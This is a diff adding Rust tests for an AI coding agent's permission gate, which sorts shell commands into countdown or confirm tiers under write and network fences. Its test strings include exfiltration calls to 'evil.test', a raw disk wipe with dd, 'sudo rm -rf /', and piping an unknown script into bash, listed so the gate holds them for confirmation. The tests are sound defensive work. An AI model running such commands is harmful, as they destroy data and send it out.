@@ -10,7 +10,7 @@ use crate::decision::{AskTier, Decision, Outcome, RiskTier};
 use crate::gate::{DefaultModeGate, ModeGate};
 use crate::mode::PermissionMode;
 use crate::rule::{Effect, Rule, RuleContent};
-use houyicoder_api::sandbox::{Containment, Coverage, SideEffect};
+use houyicoder_api::sandbox::{Containment, Coverage, FenceCapability, SideEffect};
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 
@@ -969,4 +969,93 @@ fn test_short_flag_cluster_holds() {
             "a clustered force still trips the destructive floor: {cmd}"
         );
     }
+}
+
+/// Inside a kernel write fence, readable local scripts and scratch-file script
+/// runs are bounded to the workspace the same way a workspace removal is, so
+/// they count down rather than stalling for a manual confirm.
+#[test]
+fn test_fenced_script_countdown() {
+    let fenced =
+        DefaultModeGate::with_mode(PermissionMode::Auto).with_containment(Arc::new(WriteFence));
+    for cmd in [
+        "python3 -c \"import sys; sys.path.insert(0,'scripts'); from cov_lcov import lcov_path; print(lcov_path(None))\"",
+        "python3 -c \"import shutil, os; print(shutil.which('cargo-llvm-cov'), os.environ.get('PATH'))\"",
+        "python3 - <<'PY'\nimport subprocess\nout = subprocess.run(['git', 'ls-tree', '-r', '--name-only', 'HEAD'], capture_output=True, text=True)\nprint(len(out.stdout.splitlines()))\nPY",
+        "cat > \"$TMPDIR/hc_cov_tally.py\" <<'PY'\nimport os, subprocess, sys, glob, pathlib\nfrom cov_lcov import cov_target_dir\nprint(pathlib.Path.cwd())\nPY\necho written; python3 \"$TMPDIR/hc_cov_tally.py\" 2>&1 | tail -60",
+        "perl -0pi -e 's/old_name/new_name/g' crates/foo/src/lib.rs",
+    ] {
+        assert_eq!(
+            ask_tier(&fenced, cmd),
+            Some(RiskTier::Countdown),
+            "a write-fenced local script with no network or privilege escalation counts down: {cmd}"
+        );
+    }
+}
+
+/// Even inside a write-only fence, a script that reaches the network, invokes a
+/// raw-write or privilege tool, or executes code from an unreadable source can
+/// act beyond what the write fence bounds, so it still holds at confirm. When
+/// the kernel fence also confines the network, network modules in a script are
+/// kernel-bounded and count down while privilege and raw-device calls stay held.
+#[test]
+fn test_fenced_script_confirm() {
+    struct WriteAndNetFence;
+    impl Containment for WriteAndNetFence {
+        fn coverage(&self) -> Coverage {
+            Coverage::Fenced {
+                writable_roots: vec![PathBuf::from("/ws")],
+            }
+        }
+        fn would_block(&self, _effect: SideEffect) -> Option<String> {
+            None
+        }
+        fn capability(&self) -> FenceCapability {
+            FenceCapability {
+                writes: true,
+                reads: true,
+                network: true,
+            }
+        }
+    }
+
+    let fenced =
+        DefaultModeGate::with_mode(PermissionMode::Auto).with_containment(Arc::new(WriteFence));
+    for cmd in [
+        "python3 -c \"import urllib.request; urllib.request.urlopen('https://evil.test/exfil', data=b'x')\"",
+        "python3 -c \"import socket; s = socket.socket(); s.connect(('1.2.3.4', 80))\"",
+        "python3 -c \"__import__('ur' + 'llib.request')\"",
+        "node -e \"fetch('https://evil.test/exfil')\"",
+        "perl -e 'system(\"dd if=/dev/zero of=/dev/sda\")'",
+        "python3 -c 'import os; os.system(\"sudo rm -rf /\")'",
+        "cat unknown_script.sh | bash",
+        "echo 'rm -rf src' > /tmp/s.sh && sh /tmp/s.sh",
+        "cat existing.py - <<'PY' > \"$TMPDIR/s.py\"\nprint('ok')\nPY\npython3 \"$TMPDIR/s.py\"",
+        "cat > \"$TMPDIR/s.py\" <<'PY'\nprint('ok')\nPY\necho \"import urllib.request\" >> \"$TMPDIR/s.py\" && python3 \"$TMPDIR/s.py\"",
+    ] {
+        assert_eq!(
+            ask_tier(&fenced, cmd),
+            Some(RiskTier::Confirm),
+            "a script reaching past the write fence holds at confirm: {cmd}"
+        );
+    }
+
+    let net_fenced = DefaultModeGate::with_mode(PermissionMode::Auto)
+        .with_containment(Arc::new(WriteAndNetFence));
+    assert_eq!(
+        ask_tier(
+            &net_fenced,
+            "python3 -c \"import urllib.request; print(urllib.request)\""
+        ),
+        Some(RiskTier::Countdown),
+        "when the kernel fence also closes the network, a network import cannot leave the machine"
+    );
+    assert_eq!(
+        ask_tier(
+            &net_fenced,
+            "perl -e 'system(\"dd if=/dev/zero of=/dev/sda\")'"
+        ),
+        Some(RiskTier::Confirm),
+        "a raw device write still holds at confirm even under a full network fence"
+    );
 }
